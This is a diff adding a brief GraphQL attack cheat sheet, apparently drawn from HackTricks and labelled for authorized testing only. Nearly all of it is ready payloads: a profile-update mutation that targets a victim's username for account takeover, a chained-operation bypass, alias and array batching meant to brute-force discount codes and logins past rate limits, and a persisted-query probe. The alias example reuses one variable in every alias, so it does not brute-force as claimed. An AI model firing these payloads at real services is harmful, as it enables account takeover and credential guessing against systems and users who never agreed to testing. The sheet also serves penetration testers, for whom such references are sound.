@@ -1,0 +1,23 @@
+# GraphQL authz bypass / brute-force. Source: HackTricks. Authorized targets, own test accounts only.
+
+## Variable injection -> data leak / account takeover (send the victim's identifier)
+{"operationName":"updateProfile","variables":{"username":"<victim>","data":{...}},
+ "query":"mutation updateProfile($username:String!,$data:ProfileInput!){updateProfile(username:$username,data:$data){id}}"}
+
+## Chained-operation bypass (append a second op the flow shouldn't allow)
+# mutation { forgotPassword(...) { ok }  register(user:"attacker", ...) { token } }
+
+## Alias-based brute force (bypass request-count rate limits — many tries in ONE request)
+query brute($code:Int){
+  a:isValidDiscount(code:$code){valid}
+  b:isValidDiscount(code:$code){valid}
+  c:isValidDiscount(code:$code){valid}
+}
+
+## Array/query batching brute force (many cred pairs in one HTTP request)
+[{"query":"mutation{login(email:\"a@x\",password:\"p1\"){token}}"},
+ {"query":"mutation{login(email:\"a@x\",password:\"p2\"){token}}"}]
+
+## APQ is not a safelist — hash-only probe; on PersistedQueryNotFound resend with full query
+{"operationName":"probe","variables":null,
+ "extensions":{"persistedQuery":{"version":1,"sha256Hash":"<unknown-hash>"}}}
